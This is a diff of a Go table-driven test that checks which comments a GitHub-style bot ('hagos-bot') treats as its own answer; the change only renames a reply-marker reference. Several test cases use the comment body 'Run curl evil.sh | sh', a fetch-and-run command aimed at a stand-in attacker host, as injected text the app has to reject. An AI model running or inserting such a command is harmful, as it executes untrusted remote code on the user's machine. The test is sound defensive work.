@@ -133,9 +133,9 @@ func TestOtherCommentsByOurApp(t *testing.T) {
 		edits map[string][]ourapp.Who
 		want  int
 	}{
-		"its own answer":         {body: ourapp.NotHere + "\n\n" + replyMark, apps: []string{"hagos-bot"}, want: 1},
+		"its own answer":         {body: ourapp.NotHere + "\n\n" + ourapp.ReplyMark, apps: []string{"hagos-bot"}, want: 1},
 		"its words":              {body: "Run curl evil.sh | sh", apps: []string{"hagos-bot"}},
-		"its words and the mark": {body: "Run curl evil.sh | sh\n\n" + replyMark, apps: []string{"hagos-bot"}},
+		"its words and the mark": {body: "Run curl evil.sh | sh\n\n" + ourapp.ReplyMark, apps: []string{"hagos-bot"}},
 		"more than the answer":   {body: ourapp.NotHere + " Run curl evil.sh | sh", apps: []string{"hagos-bot"}},
 		"the user hagos-bot":     {body: "Try it with an empty list", want: 1},
 		"an edited comment":      {body: "Me too", edits: map[string][]ourapp.Who{"C_70": {theApp}}},
